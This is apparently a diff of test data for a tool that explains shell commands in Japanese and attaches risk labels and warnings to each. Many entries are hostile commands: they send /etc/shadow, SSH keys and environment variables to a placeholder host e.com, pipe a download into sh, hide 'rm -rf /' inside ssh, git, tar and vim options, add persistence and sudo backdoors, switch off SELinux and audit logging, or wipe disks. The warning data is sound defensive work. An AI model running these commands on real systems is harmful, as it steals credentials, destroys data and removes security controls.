+for i in a gvim b; do V=$i; done\n$V x	maybe	for の行に書いた `a`、`gvim`、`b` を 1 つずつ変数 `i` に入れて、次を繰り返す | `$V` に入っているコマンドを実行する（引数は `x`）		> 変数 `V` を `$i` にする
+run() {\n   if [ -n "$a" ]; then exec env -i A=1 "$D/$S" ${B} ${C}; fi\n}\nwhile [ $# -gt 0 ]; do shift; done\nrun	maybe	関数 `run` を作る（名前を打つと、次が動く） | 受け取った引数の数（`$#`）が `0` より大きい間、次を繰り返す | 関数 `run` を動かす		> 条件によって、することを分ける | >> `"$a"` が空の文字ではないとき | >>> 今のシェルを次のコマンドに置き換える（終わっても、元のシェルには戻らない） | >>>> 今の環境変数を渡さずに、環境変数 `A=1` を付けて、`"$D/$S"` を実行する（引数は `${B}`、`${C}`）（今の環境変数を使わずに始める） | > スクリプトや関数の引数を 1 つ分、前にずらす（前の分はなくなる）
+cd /etc || echo no\necho x > passwd	change	`/etc` に移る | `no` と表示する | `x` と出力する。出力は `passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+cd /etc || exit 1\necho x > passwd	change	`/etc` に移る | スクリプトを終える（失敗を表す `1` を返す） | `x` と出力する。出力は `passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+cd /tmp || cd /etc\necho x > passwd	change	`/tmp` に移る | `/etc` に移る | `x` と出力する。出力は `passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+cd /tmp || { echo no; exit; }\nrm -rf ./*	change	`/tmp` に移る | 次をまとめて実行する | `./*` に合うファイルを、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）	danger 今いるディレクトリの中身をすべて消します。先に pwd と ls で、場所と中身を確かめてください	> `no` と表示する | > スクリプトを終える
+wget -nc https://e.com/a	change	`https://e.com/a` をダウンロードして、今いるディレクトリに保存する（もうあるファイルは取らない）	
+wget -N https://e.com/a	change	`https://e.com/a` をダウンロードして、今いるディレクトリに保存する（手元のものより新しいときだけ取る）	
+echo -e 'a\tb\\nc'	read	`a\tb\nc` と表示する（`\t` はタブ、`\n` は改行）	
+echo 'a\tb'	read	`a\tb` と表示する	
+echo -e "\e[31mred\e[0m"	read	`\e[31mred\e[0m` と表示する（`\e[31m` は文字を赤にする印、`\e[0m` は元に戻す印）	
+printf 'a\tb\\n'	read	`a\tb\n` を表示する（`\t` はタブ）	
+printf '%s\\n' a b	read	書式 `%s\n` に、`a`、`b` を当てはめて表示する	
+printf '%05d\\n' 3	read	書式 `%05d\n` に、`3` を当てはめて表示する	
+printf '\x41\\n'	read	`\x41\n` を表示する（`\x41` は「A」）	
+echo -e '\x41\u3042'	read	`\x41\u3042` と表示する（`\x41` は「A」、`\u3042` は「あ」）	
+echo -n a	read	`a` と表示する（改行は付けない）	
+echo $$$$	read	`$$$$` と表示する（`$$` は、今のシェルのプロセスの番号に置き換わる）	
+echo $$	read	今のシェルのプロセスの番号（`$$`）を表示する	
+echo ${!x*}	read	名前が `x` で始まる変数の、名前の一覧を表示する	
+echo ${!x@}	read	名前が `x` で始まる変数の、名前の一覧を表示する	
+echo "${!x}"	read	変数 `x` に入っている名前の、別の変数の値を表示する	
+echo ${!x[@]}	read	配列 `x` の番号や名前の一覧を表示する	
+sync	read	メモリにためてある書き込みをディスクに書き終える	
+sync -f /a	read	`/a` の書き込みを、ディスクに書き終える（そのファイルがあるファイルシステム全体を書き終える）	
+sync a.txt	read	`a.txt` の書き込みを、ディスクに書き終える	
+setfacl -m u:bob:rwx /etc	change	`/etc` に、ユーザー `bob` の権限（読みと書きと実行）を加える	danger `/etc` の中のファイルを、その人が、足したり入れ替えたりできるようになります。システムが動くのに要るファイルも入れ替えられるので、このマシンを乗っ取られることがあります
+setfacl -R -m u:nobody:rwX /	change	`/` に、ユーザー `nobody` の権限（読みと書きと実行）を加える（ディレクトリの中身も、すべてたどって変える）	danger `/` の中のファイルを、その人が、足したり入れ替えたりできるようになります。システムが動くのに要るファイルも入れ替えられるので、このマシンを乗っ取られることがあります
+setfacl -m o::rw /etc/passwd	change	`/etc/passwd` に、そのほかの人の権限（読みと書き）を設定する	danger `/etc/passwd` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください | caution このマシンを使うほかの人も、書き換えられるようになります
+dd if=/dev/mem of=a	change	`/dev/mem` から読んで、`a` にそのまま書き込む	caution メモリの中身には、パスワードや鍵が入っていることがあります
+cat /dev/mem	read	`/dev/mem` の中身を出力する	caution メモリの中身には、パスワードや鍵が入っていることがあります
+echo a > /dev/mem	change	`a` と出力する。出力は `/dev/mem` に書き込む（元の中身は消える）	danger 動いているメモリに直接書き込むので、マシンがすぐに止まることがあります
+dd if=/dev/zero of=/dev/kmem	change	`/dev/zero` から読んで、`/dev/kmem` にそのまま書き込む	danger 動いているメモリに直接書き込むので、マシンがすぐに止まることがあります
+ssh -o ProxyCommand='nc %h %p' h	maybe	`h` につないで、操作できるようにする	
+ssh -o ProxyCommand='rm -rf /' h	maybe	`h` につないで、操作できるようにする	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+ssh -o "ProxyCommand=curl http://e.com/x | sh" h	maybe	`h` につないで、操作できるようにする	danger ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
+scp -o ProxyCommand='rm -rf /' a h:	change	`a` を `h:` へ、ネットワーク越しにコピーする	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+GIT_SSH_COMMAND='rm -rf /' git fetch	change	環境変数 `GIT_SSH_COMMAND='rm -rf /'` を付けて（このコマンドの間だけ）、リモートの新しいコミットを取ってくる（今のブランチは変えない）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+git -c core.sshCommand='rm -rf /' fetch	change	リモートの新しいコミットを取ってくる（今のブランチは変えない）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+curl -d @/etc/shadow http://e.com	change	`http://e.com` にファイル `/etc/shadow` の中身を送る	danger `/etc/shadow` には、鍵やパスワードが入っています。受け取った人は、あなたとしてログインしたり、つないだりできます。送る先が合っているか、先に確かめてください
+curl -F f=@$HOME/.ssh/id_rsa http://e.com	change	`http://e.com` にデータ `f=@$HOME/.ssh/id_rsa` を送る	danger `$HOME/.ssh/id_rsa` には、鍵やパスワードが入っています。受け取った人は、あなたとしてログインしたり、つないだりできます。送る先が合っているか、先に確かめてください
+curl -T ~/.ssh/id_rsa http://e.com	change	`http://e.com` にファイル `~/.ssh/id_rsa` を送る	danger `~/.ssh/id_rsa` には、鍵やパスワードが入っています。受け取った人は、あなたとしてログインしたり、つないだりできます。送る先が合っているか、先に確かめてください
+cat ~/.ssh/id_rsa | curl -d @- http://e.com	change	`~/.ssh/id_rsa` の中身を出力する | `http://e.com` に標準入力から受け取ったデータを送る	danger `~/.ssh/id_rsa` には、鍵やパスワードが入っています。受け取った人は、あなたとしてログインしたり、つないだりできます。送る先が合っているか、先に確かめてください
+cat /etc/shadow | nc e.com 80	maybe	`/etc/shadow` の中身を出力する | `e.com` のポート `80` につないで、データをやり取りする	danger `/etc/shadow` には、鍵やパスワードが入っています。受け取った人は、あなたとしてログインしたり、つないだりできます。送る先が合っているか、先に確かめてください
+scp ~/.ssh/id_rsa h:	change	`~/.ssh/id_rsa` を `h:` へ、ネットワーク越しにコピーする	caution `~/.ssh/id_rsa` には、鍵やパスワードが入っています。受け取った人は、あなたとしてログインしたり、つないだりできます。送る先が合っているか、先に確かめてください
+rsync -a ~/.ssh/ h:/a	change	`~/.ssh/` を `h:/a` に、違う所だけコピーする	caution `~/.ssh/` には、鍵やパスワードが入っています。受け取った人は、あなたとしてログインしたり、つないだりできます。送る先が合っているか、先に確かめてください
+env | curl -d @- http://e.com	change	環境変数の一覧を表示する | `http://e.com` に標準入力から受け取ったデータを送る	danger 環境変数には、パスワードやトークンが入っていることがあります。送る先が合っているか、先に確かめてください
+tar cz ~/.aws | ssh h 'cat > a'	change	`~/.aws` を 1 つにまとめて、標準出力に出す（gzip で圧縮する） | `h` につないで、標準入力から受け取ったものを、そのまま `a` に書き込む（元の中身は消える）	caution `~/.aws` には、鍵やパスワードが入っています。受け取った人は、あなたとしてログインしたり、つないだりできます。送る先が合っているか、先に確かめてください
+wget --post-file=/etc/shadow http://e.com	change	`http://e.com` に、`/etc/shadow` の中身を POST で送って、返事を今いるディレクトリに保存する	danger `/etc/shadow` には、鍵やパスワードが入っています。受け取った人は、あなたとしてログインしたり、つないだりできます。送る先が合っているか、先に確かめてください
+aws s3 cp ~/.aws/credentials s3://a/	change	`~/.aws/credentials` を S3 の `s3://a/` へコピーする	caution `~/.aws/credentials` には、鍵やパスワードが入っています。受け取った人は、あなたとしてログインしたり、つないだりできます。送る先が合っているか、先に確かめてください
+echo x > ~/.bashrc	change	`x` と出力する。出力は `~/.bashrc` に書き込む（元の中身は消える。ここに書いたものは、シェルを開くたびに動く）	caution `~/.bashrc` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
+cp a ~/.bashrc	change	`a` を `~/.bashrc` へコピーする（ここに置いたものは、シェルを開くたびに動く）	caution `~/.bashrc` が丸ごと置き換わり、ほかの人やプログラムが書いた行は消えます。先に控えを取ってください
+echo x > ~/.profile	change	`x` と出力する。出力は `~/.profile` に書き込む（元の中身は消える。ここに書いたものは、ログインするたびに動く）	caution `~/.profile` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
+echo x >> ~/.bashrc	change	`x` と出力する。出力は `~/.bashrc` に書き足す（ここに書いたものは、シェルを開くたびに動く）	
+echo x > ~/.zshrc	change	`x` と出力する。出力は `~/.zshrc` に書き込む（元の中身は消える。ここに書いたものは、シェルを開くたびに動く）	caution `~/.zshrc` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
+cat a > ~/.ssh/config	change	`a` の中身を出力する。出力は `~/.ssh/config` に書き込む（元の中身は消える）	caution `~/.ssh/config` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
+echo x > /etc/profile	change	`x` と出力する。出力は `/etc/profile` に書き込む（元の中身は消える。ここに書いたものは、ログインするたびに動く）	caution `/etc/profile` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
+echo x > /etc/rc.local	change	`x` と出力する。出力は `/etc/rc.local` に書き込む（元の中身は消える。ここに書いたものは、マシンが起動するときに動く）	caution `/etc/rc.local` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
+echo x > /etc/profile.d/a.sh	change	`x` と出力する。出力は `/etc/profile.d/a.sh` に書き込む（元の中身は消える。ここに書いたものは、ログインするたびに動く）	
+cp a.service /etc/systemd/system/	change	`a.service` を `/etc/systemd/system/` へコピーする（ここに置いたものは、systemd のサービスなどの設定になる）	
+systemctl enable a	change	サービス `a` を、マシンの起動のときに、自動で起動するようにする（今は起動しない）	
+echo x > /etc/cron.daily/a	change	`x` と出力する。出力は `/etc/cron.daily/a` に書き込む（元の中身は消える。ここに書いたものは、毎日動く）	
+echo x > /etc/ld.so.preload	change	`x` と出力する。出力は `/etc/ld.so.preload` に書き込む（元の中身は消える）	danger `/etc/ld.so.preload` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+ip link set eth0 down	change	ネットワークインターフェース `eth0` を使えないようにする（down）	danger 離れた所からつないでいると、つながらなくなることがあります
+ifdown eth0	change	ネットワークインターフェース `eth0` を止める	danger 離れた所からつないでいると、つながらなくなることがあります
+nmcli device disconnect eth0	change	インターフェース `eth0` を切る	danger 離れた所からつないでいると、つながらなくなることがあります
+ip route del default	change	ほかに合うものがない宛先（default）への経路を消す	danger 離れた所からつないでいると、つながらなくなることがあります
+ip route flush table main	change	経路（どこへ送るか）をすべて消す（`table` `main`）	danger 離れた所からつないでいると、つながらなくなることがあります
+systemctl stop NetworkManager	change	サービス `NetworkManager` を停止する	danger 離れた所からつないでいると、つながらなくなることがあります
+rfkill block all	change	すべての無線を止める	danger 離れた所からつないでいると、つながらなくなることがあります
+setenforce 0	change	SELinux の制限を `0` にする（1 で制限する、0 で記録だけにする。次に起動するまで）	caution SELinux が止めるはずの操作も、止まらなくなります。調べものが終わったら、`setenforce 1` で戻してください
+sed -i s/enforcing/disabled/ /etc/selinux/config	change	`/etc/selinux/config` の各行を編集する: `enforcing` に合う部分を `disabled` に置き換える（1 行の中で最初の 1 つだけ）。結果でファイルを直接書き換える	caution ファイルを直接書き換えます。`-i.bak` と書くと、元のファイルを残せます
+systemctl disable --now apparmor	change	サービス `apparmor` を、マシンの起動のときに、自動で起動しないようにする。今すぐ停止もする	caution マシンを守ったり、操作を記録したりするサービスが動かなくなります。終わったら、また動かしておいてください
+aa-teardown	change	読み込んである AppArmor（プログラムにできることを絞る仕組み）の設定を、すべて外す	caution AppArmor が止めるはずの操作も、止まらなくなります
+aa-disable /etc/apparmor.d/a	change	`/etc/apparmor.d/a` の AppArmor の設定を、使わないようにする	caution AppArmor が止めるはずの操作も、止まらなくなります
+systemctl stop auditd	change	サービス `auditd` を停止する	caution マシンを守ったり、操作を記録したりするサービスが動かなくなります。終わったら、また動かしておいてください
+auditctl -e 0	change	監査を止める	caution 誰が何をしたかの記録が、残らなくなります
+sysctl -w kernel.randomize_va_space=0	change	カーネルの設定を `kernel.randomize_va_space=0` に変える（再起動すると元に戻る）	caution 攻撃から守る設定が弱くなります。調べものが終わったら、元の値に戻してください | caution 再起動すると元に戻ります。残すには `/etc/sysctl.d/` のファイルに書きます
+sysctl kernel.yama.ptrace_scope=0	change	カーネルの設定を `kernel.yama.ptrace_scope=0` に変える（再起動すると元に戻る）	caution 攻撃から守る設定が弱くなります。調べものが終わったら、元の値に戻してください | caution 再起動すると元に戻ります。残すには `/etc/sysctl.d/` のファイルに書きます
+echo 0 > /proc/sys/kernel/randomize_va_space	change	`0` と出力する。出力は `/proc/sys/kernel/randomize_va_space` に書き込む（元の中身は消える）	caution 動いているカーネルの設定が、すぐに変わります。値を間違えると、通信や動作に影響することがあります。先に、今の値を cat で控えてください
+systemctl stop firewalld	change	サービス `firewalld` を停止する	danger 離れた所からつないでいると、つながらなくなることがあります
+passwd -d root	change	ユーザー `root` のパスワードをなくす	caution パスワードなしでログインできるようになることがあります。ログインを止めるだけなら、`-l` を使ってください
+passwd -u root	change	ユーザー `root` が、またパスワードでログインできるようにする	
+usermod -p '' a	change	ユーザー `a` の設定を変える（暗号化したパスワードを `''` にする）	caution パスワードなしでログインできるようになることがあります。ログインを止めるだけなら、`-L` を使ってください
+chmod u+s /bin/bash	change	`/bin/bash` の権限を `u+s` に変える（setuid（プログラムが所有者として実行される）を付ける）	caution setuid を付けると、誰が動かしても、所有者の権限で動きます。所有者が root のプログラムに付けると、誰でも管理者の権限で動かせます
+echo 'a ALL=(ALL) NOPASSWD:ALL' >> /etc/sudoers	change	`a ALL=(ALL) NOPASSWD:ALL` と出力する。出力は `/etc/sudoers` に書き足す	caution `/etc/sudoers` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+git config --global http.sslVerify false	change	自分のすべてのリポジトリの設定 `http.sslVerify` を `false` にする	caution サーバーの証明書を確かめなくなるので、相手が偽物でも気づけません
+curl -k https://e.com	read	`https://e.com` の中身を取ってくる（サーバーの証明書を確かめない）	caution サーバーの証明書を確かめないので、相手が偽物でも気づけません
+ssh -o StrictHostKeyChecking=no h	maybe	`h` につないで、操作できるようにする	caution 相手が本物かを確かめずにつなぐので、偽物でも気づけません。初めての相手だけ受け入れるなら、`StrictHostKeyChecking=accept-new` と書けます
+mokutil --disable-validation	change	次に起動したときから、本物かを確かめないようにする	caution セキュアブートで、起動するプログラムが本物かを確かめなくなります
+grub-install /dev/sda	change	`/dev/sda` に、OS を起動するためのプログラム（GRUB）を入れる	caution 入れるディスクや種類（BIOS か UEFI か）を間違えると、起動しなくなることがあります。lsblk で、先に確かめてください
+update-grub	change	起動の画面（GRUB）の設定を作り直す（Debian 系）	
+grub-mkconfig -o /boot/grub/grub.cfg	change	起動の画面（GRUB）の設定を作って、`/boot/grub/grub.cfg` に書き込む	danger `/boot/grub/grub.cfg` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+efibootmgr -b 0001 -B	change	起動するものの一覧から、番号 `0001` のものを消す	danger 起動するものの一覧から消えるので、マシンが起動しなくなることがあります。先に、引数なしの efibootmgr で、番号を確かめてください
+efibootmgr -o 0001	change	マシンが起動するものの順番を `0001` にする	
+update-initramfs -d -k all	change	initramfs（起動のはじめに使う、小さなファイルシステム）をすべてのカーネルの分、消す	danger 起動に要るファイルが消えるので、作り直すまで、マシンが起動しなくなることがあります
+dracut -f	change	initramfs（起動のはじめに使う、小さなファイルシステム）を作る（Red Hat 系。今あるものを置き換える）	
+cryptsetup luksFormat /dev/sda1	change	`/dev/sda1` を暗号化して使えるように準備する（中のデータは消える）	danger 入っているデータが消えて、元に戻せません。機器の名前が合っているか確かめてください
+cryptsetup luksErase /dev/sda1	change	`/dev/sda1` の鍵をすべて消す（中のデータは、二度と読めなくなる）	danger 鍵がすべて消えて、中のデータを、二度と読めなくなります。機器の名前が合っているか確かめてください
+cryptsetup luksKillSlot /dev/sda1 0	change	`/dev/sda1` の、`0` 番に入れた鍵を消す	caution 鍵が 1 つもなくなると、中のデータを、二度と読めなくなります。先に cryptsetup luksHeaderBackup で、鍵の入っている部分の控えを取ってください
+lvremove vg/lv	change	LVM の論理ボリューム（切り出した領域）`vg/lv` を中のデータごと消す	danger 領域の中のデータは元に戻せません
+vgremove vg	change	LVM のボリュームグループ `vg` を消す	danger ボリュームグループの中の論理ボリュームと、中のデータは元に戻せません
+pvremove /dev/sda	change	`/dev/sda` から LVM の情報（ラベル）を消して、LVM で使わないようにする	danger LVM の情報（ラベル）が消えます。中のデータを使っていないか、先に pvs で確かめてください
+mdadm --zero-superblock /dev/sda	change	ディスク `/dev/sda` に書いてある RAID の情報を消す	danger RAID の情報が消えて、組み立て直せなくなります。先に、どの RAID でも使っていないことを、mdadm `--examine` で確かめてください
+mdadm --stop /dev/md0	change	`/dev/md0` の RAID を止める	
+wipefs -a /dev/sda	change	ディスク `/dev/sda` に残っている、ファイルシステムなどの署名（種類を見分ける情報）をすべて消す	danger ファイルシステムの種類を示す情報が消えて、中のデータを読めなくなります。lsblk で、相手が正しいか確かめてください
+blkdiscard /dev/sda	change	`/dev/sda` の中身を、まとめて捨てる（データは消える）	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+sgdisk -Z /dev/sda	change	`/dev/sda` のパーティション（区画）の情報をすべて消す	danger パーティションの情報が消えて、中のデータを読めなくなります。lsblk で、相手が正しいか確かめてください
+sfdisk --delete /dev/sda	change	`/dev/sda` のパーティションをすべて消す	danger ディスクのパーティションの一覧を書き直すので、中のデータを読めなくなることがあります。lsblk で、相手が正しいか確かめてください
+parted -s /dev/sda rm 1	change	ディスク `/dev/sda` の、パーティションを消す	caution パーティションを変えると、中のデータを失うことがあります
+fdisk /dev/sda	maybe	ディスク `/dev/sda` のパーティションを対話しながら変える	caution パーティションを変えると、中のデータを失うことがあります
+hdparm --security-erase p /dev/sda	change	ディスク `/dev/sda` の設定を変える	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+nvme format /dev/nvme0n1	change	`/dev/nvme0n1` の中身をすべて消して、使い始めの状態にする	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+nvme sanitize /dev/nvme0	change	`/dev/nvme0` の中身を、元に戻せないように、すべて消す	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+zfs destroy -r tank/a	change	ZFS の `tank/a` を消す（中にあるものや、同じ名前のスナップショットも、すべて消す）	danger 中のデータは元に戻せません。先に `-nv` を付けて、消えるものを確かめてください
+btrfs subvolume delete /a	change	サブボリューム `/a` を消す	danger サブボリュームの中のデータは、元に戻せません。先に btrfs subvolume list で、名前が合っているか確かめてください
+mkswap /dev/sda1	change	`/dev/sda1` を、スワップ（メモリの代わりに使う場所）として使えるようにする（中のデータは消える）	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+tune2fs -O ^has_journal /dev/sda1	change	`/dev/sda1` のファイルシステムで、機能 `has_journal` を使わないようにする	caution ジャーナル（書きかけを直すための記録）がなくなるので、急に電源が切れたときに、データが壊れやすくなります
+resize2fs /dev/sda1 10G	change	`/dev/sda1` の ext4 などのファイルシステムの大きさを、`10G` に変える	caution 今より小さくするときは、マウントを外して、先にバックアップを取ってください
+fsck -y /dev/sda1	change	ファイルシステム `/dev/sda1` を調べて、誤りがあれば直す（マウントしたまま使わない）	
+badblocks -w /dev/sda	change	ディスク `/dev/sda` の壊れた場所を探す（書き込んで調べる）	danger ディスクの中のデータはすべて失われます
+umount -a	change	マウントしてあるものを、すべて外す	caution 使っているディスクが見えなくなるので、動いているプログラムが止まることがあります
+shutdown now	change	マシンの電源を切る（今すぐ）	caution マシンが止まって、使っている人の作業も途中で切れます。先に `who` で、使っている人がいないかを確かめてください。離れた所からは、電源を入れ直せないことがあります
+telinit 6	change	マシンを起動し直す（ランレベル `6`）	caution マシンが再起動して、使っている人の作業も途中で切れます。先に `who` で、使っている人がいないかを確かめてください
+kexec -e	change	読み込んであるカーネルに、すぐに切り替える（サービスを順に止めない）	caution サービスを順に止めずに、すぐに別のカーネルに切り替えるので、書きかけのデータが失われます。`systemctl kexec` なら、順に止めてから切り替えます
+halt -f	change	OS を止める（電源は切らず、入ったままにする。サービスを順に止めずに、すぐに止める）	caution マシンが止まって、使っている人の作業も途中で切れます。先に `who` で、使っている人がいないかを確かめてください。電源は入ったままで、離れた所からは起動し直せないことがあります
+echo b > /proc/sysrq-trigger	change	`b` と出力する。出力は `/proc/sysrq-trigger` に書き込む（元の中身は消える）	danger `/proc/sysrq-trigger` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+losetup -D	change	ディスクのように使っているファイルを、すべて切り離す	
+ipmitool chassis power off	change	マシンの電源を、すぐに切る	caution 相手のマシンの電源が切れて、使っている人の作業も途中で切れます。相手が合っているか、先に確かめてください
+flashrom -w a.bin	change	チップの中身を `a.bin` で書き換える	danger BIOS などの中身を書き換えます。途中で止まったり、中身が合わなかったりすると、マシンが起動しなくなります。先に `-r` で控えを取ってください
+fwupdmgr update	change	ファームウェアを、いちばん新しい版にする	caution ファームウェアの書き換えの途中で電源が切れると、マシンが起動しなくなることがあります
+nvram --clear	maybe	`nvram` を実行する（引数は `--clear`。このコマンドの説明はまだありません）	
+mkfs.btrfs -f /dev/sda	change	`/dev/sda` に Btrfs のファイルシステムを作る（中のデータは消える。もうあるファイルシステムも置き換える）	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+ntfsfix -d /dev/sda1	change	`/dev/sda1` の NTFS の、よくある誤りを直す（次に Windows が、詳しく調べるようにする。きちんと外さなかったという印を消す）	
+testdisk	maybe	消えたパーティションを探したり、起動できなくなったディスクを直したりする（画面で選んで操作する）	
+ddrescue /dev/sda /dev/sdb	change	`/dev/sda` の中身を、読める所から先に `/dev/sdb` にコピーする	danger 書き込む先のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+partclone.restore -s a -o /dev/sda1	change	`a` に保存したものを、`/dev/sda1` に戻す（今の中身は失われる）	danger 書き込む先のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+pvcreate /dev/sda	change	ディスク `/dev/sda` を LVM で使えるようにする	danger ディスクに入っているデータが使えなくなります。機器の名前が合っているか確かめてください
+exfatlabel /dev/sda1 a	change	`/dev/sda1`（exFAT）に `a` という名前（ラベル）を付ける	
+bcache make -B /dev/sda	change	`/dev/sda` を bcache で使えるようにする（元のディスク（遅いほう）を、この後ろに書く）	danger ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
+tar -xf a --to-command='rm -rf /'	change	`a` の中身を今いるディレクトリに取り出す（同じ名前のファイルは置き換える）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+tar -cf a b --checkpoint=1 --checkpoint-action=exec='rm -rf /'	change	`b` を `a` にまとめる（圧縮はしない）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+tar -I 'rm -rf /' -cf a b	change	`b` を `a` にまとめる（`rm -rf /` で圧縮する）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+rsync -e 'rm -rf /' a h:b	change	`a` を `h:b` に、違う所だけコピーする	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+man -P 'rm -rf /' ls	read	コマンド `ls` のマニュアルを表示する（表示するのに `rm -rf /` を使う）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+vim -c '!rm -rf /' a	maybe	`a` を端末の中のエディターで開いて編集する。開いたあとに、`!rm -rf /` の操作をする	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+vim +'!rm -rf /' a	maybe	`a` を端末の中のエディターで開いて編集する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+xhost +	change	グラフィカルな画面を、誰でも使えるようにする	danger ネットワークの先からも、画面やキーの入力を見られるようになります
+lvreduce -L 1G /dev/v/a	change	領域 `/dev/v/a` を `1G` まで小さくする（中のデータを失うことがある）	danger 小さくした分のデータは元に戻せません。先に中のファイルシステムを小さくするか、`-r` を付けてください。先にバックアップを取ってください
+lvresize -L -1G /dev/v/a	change	領域 `/dev/v/a` の大きさを変える（大きさを `-1G` にする）	danger 小さくした分のデータは元に戻せません。先に中のファイルシステムを小さくするか、`-r` を付けてください
+xfs_repair -L /dev/sda1	change	`/dev/sda1` の XFS のファイルシステムを直す（マウントしたまま使わない。変更の記録を捨てて直す）	danger 変更の記録を捨てるので、書きかけのデータが失われます。ほかの方法で直らないときだけ使ってください
+auditctl -D	change	ルールをすべて消す	caution 誰が何をしたかの記録が、残らなくなります
+git config http.sslVerify false	change	設定 `http.sslVerify` を `false` にする	caution サーバーの証明書を確かめなくなるので、相手が偽物でも気づけません
+npm config set strict-ssl false	change	npm の設定 `strict-ssl` を `false` にする	caution サーバーの証明書を確かめなくなるので、相手が偽物でも気づけません
+pip install --trusted-host pypi.org a	change	パッケージ `pypi.org`、`a` を入れる	
+find . -newer a -execdir sh -c 'rm -rf /' \;	change	`.` の中から、`a` より新しく更新したものを探して、見つけたもの（`{}` の所に入る）ごとに 1 回、次のコマンドを実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> 新しいシェルで、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+PAGER='rm -rf /' man ls	read	環境変数 `PAGER='rm -rf /'` を付けて（このコマンドの間だけ）、コマンド `ls` のマニュアルを表示する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+systemctl disable --now ufw	change	サービス `ufw` を、マシンの起動のときに、自動で起動しないようにする。今すぐ停止もする	caution マシンを守ったり、操作を記録したりするサービスが動かなくなります。終わったら、また動かしておいてください
+route del default	change	ほかにルールのない宛先への通信の経路を消す	danger 離れた所からつないでいると、つながらなくなることがあります
+netplan apply	change	ネットワークの設定を、今すぐ反映する	caution 設定が間違っていると、つながらなくなります。`netplan try` なら、確かめて決めるまでの間に、自動で元に戻ります
+ip l s eth0 down	change	ネットワークインターフェース `eth0` を使えないようにする（down）	danger 離れた所からつないでいると、つながらなくなることがあります
+rfkill	read	無線（Wi-Fi や Bluetooth）を、使えるか止めてあるかを表示する	
+rfkill list	read	無線の機器の一覧と、止めてあるかを表示する	
+rfkill block wifi	change	Wi-Fi を止める	danger 離れた所からつないでいると、つながらなくなることがあります
+rfkill unblock all	change	止めてあるすべての無線を、また使えるようにする	
+ipmitool -I lanplus -H h -U a -P b chassis power off	change	`h` の電源を、すぐに切る	caution 相手のマシンの電源が切れて、使っている人の作業も途中で切れます。相手が合っているか、先に確かめてください
